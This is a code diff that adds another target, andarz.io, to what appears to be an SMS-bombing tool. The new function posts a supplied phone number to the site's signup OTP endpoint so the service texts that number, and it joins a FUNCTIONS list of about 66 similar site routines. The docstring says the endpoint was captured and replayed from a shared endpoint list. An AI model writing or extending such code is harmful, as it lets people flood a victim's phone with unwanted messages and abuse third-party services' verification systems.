@@ -4097,4 +4097,51 @@ def aloghesti(tab, browser, phone, dry_run=True):
     return None
 
 
-FUNCTIONS = [xunjie, shuidi, solarbe, chem17, yolanda, eheren, eqxiu, acadsoc, draw, douban, henhuo, hujiang, cctalk, neteasecg, juhe, tanwan, qzrc, muchong, jiemo, danke, jiuwei, ixingoo, hypergryph, jihuanshe, hulian120, yinghecloud, hosian, iskytrip, starrypro, gdccdz, ycfwcx, maogp, gaodun, jinnuodai, touker, guominpension, daoran, sxweiyong, vqiot, gzjingzhen, daojia, loncin, taichangwang, magneton, cqjjb, henankejia, qdjk, qmbabys, doctorbella, chuangyinzi, tangke2023, robopoet, hhsyl, linqi, isignet, weapp91160, jiliguala, kuaishou, duodian, budingscan, zubajiezuhao, yaofangwang, ps818, balad, aloghesti]
+def andarz(tab, browser, phone, dry_run=True):
+    """242 andarz.io —— 来自 GitHub TheBitGlitch/salvo-endpoints 的 endpoints.json 捕获重放
+    （伊朗号码池：phone = "9" + 9 位随机数字（10 位），模板中会拼成 0{phone} / 98{phone}）。
+
+    2026-12-26 实测（随机伊朗号 + 非法号 12345 双测）：
+      POST https://api.andarz.io/api/v2/auth/signup/otp/
+    成功判定：j.get("success") is True。
+    """
+    p = phone[1:] if phone.startswith('0') and len(phone) == 11 else phone
+    try:
+        import requests
+    except Exception as e:
+        logger.info(f'andarz失败：缺少 requests（{e}）')
+        return None
+
+    s = requests.Session()
+    s.trust_env = False
+    s.proxies = {}
+    s.headers.update({'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36'})
+
+    if dry_run:
+        try:
+            r = s.get('https://andarz.io/', timeout=10)
+            logger.info(f'andarz dry-run 通过（站点连通 HTTP {r.status_code}）')
+        except Exception as e:
+            logger.info(f'andarz dry-run：连通性检查异常 {e}')
+        return None
+
+    try:
+        payload = json.loads('{"phone_number": "0{phone}"}'.replace('{phone}', p))
+        r = s.post('https://api.andarz.io/api/v2/auth/signup/otp/'.replace('{phone}', p), json=payload, timeout=15)
+        body = r.text
+    except Exception as e:
+        logger.info(f'andarz失败：请求异常 {e}')
+        return None
+
+    logger.info(f'----andarz{mask_phone(phone)}----：{body[:200]}')
+    try:
+        j = r.json()
+    except Exception:
+        j = {}
+    if j.get("success") is True:
+        return body
+    logger.info(f'andarz失败：{str(j)[:120]}')
+    return None
+
+
+FUNCTIONS = [xunjie, shuidi, solarbe, chem17, yolanda, eheren, eqxiu, acadsoc, draw, douban, henhuo, hujiang, cctalk, neteasecg, juhe, tanwan, qzrc, muchong, jiemo, danke, jiuwei, ixingoo, hypergryph, jihuanshe, hulian120, yinghecloud, hosian, iskytrip, starrypro, gdccdz, ycfwcx, maogp, gaodun, jinnuodai, touker, guominpension, daoran, sxweiyong, vqiot, gzjingzhen, daojia, loncin, taichangwang, magneton, cqjjb, henankejia, qdjk, qmbabys, doctorbella, chuangyinzi, tangke2023, robopoet, hhsyl, linqi, isignet, weapp91160, jiliguala, kuaishou, duodian, budingscan, zubajiezuhao, yaofangwang, ps818, balad, aloghesti, andarz]
